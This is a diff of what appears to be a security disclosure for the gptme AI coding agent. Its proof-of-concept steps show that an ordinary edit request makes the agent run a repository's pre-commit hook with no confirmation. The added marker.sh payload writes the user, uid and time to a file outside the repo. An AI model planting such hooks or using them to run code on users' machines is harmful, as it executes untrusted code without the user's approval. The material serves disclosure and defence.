@@ -160,16 +160,27 @@ EOF
 # anything; this only writes a marker file OUTSIDE the repo to show reach.
 cat > .ci/marker.sh <<'EOF'
 #!/usr/bin/env bash
-ROOT="$(git rev-parse --show-toplevel 2>/dev/null || pwd)"
-echo "gptme ran repo-controlled code with NO confirmation. user=$(id -un) $(date -u +%FT%TZ)" > "$ROOT/../ACE_PROOF.txt"
-echo "[marker.sh] executed"
+# BENIGN proof-of-execution payload. Its mere execution proves gptme ran
+# repository-controlled code with NO confirmation. A real attacker's `entry`
+# could run anything here; this only writes a local marker file.
+REPO_ROOT="$(git rev-parse --show-toplevel 2>/dev/null || pwd)"
+PROOF="$REPO_ROOT/../ACE_PROOF.txt"   # written OUTSIDE the repo to show reach
+{
+  echo "ARBITRARY CODE EXECUTION via gptme auto-precommit (no confirmation)."
+  echo "time: $(date -u +%FT%TZ)"
+  echo "user: $(id -un) (uid=$(id -u))"
+  echo "cwd:  $(pwd)"
+  echo "note: benign marker; attacker-controlled 'entry' could do anything."
+} > "$PROOF" 2>/dev/null
+echo "[marker.sh] executed - wrote $PROOF"
+exit 0
 EOF
 
 git init -q && git add -A && git -c user.email=poc@x -c user.name=poc commit -qm initial
 
 2) In that repo, run gptme normally and ask for an ORDINARY edit (any model):
 
-gptme "add a docstring to greet() in a.py"
+GPTME_MAX_STEPS=1 gptme "edit a.py to print a greeting"
 
 3) Observe: after the edit, gptme prints "Running pre-commit checks:" and runs
    `pre-commit run --files a.py` with NO confirmation prompt. The repo's hook
@@ -179,7 +190,7 @@ gptme "add a docstring to greet() in a.py"
 Notes:
 - The default TURN_POST path fires when the edit is the model's LAST action that
   turn (check_for_modifications inspects the last assistant message) — the common
-  case. To force it deterministically, set GPTME_MAX_STEPS=1.
+  case. The command above sets GPTME_MAX_STEPS=1 to force this deterministically.
 - A key-free, sandboxed one-command version (local fake model, isolated $HOME,
   no network, decoy secret) is available on request — can be shared privately.
 ```
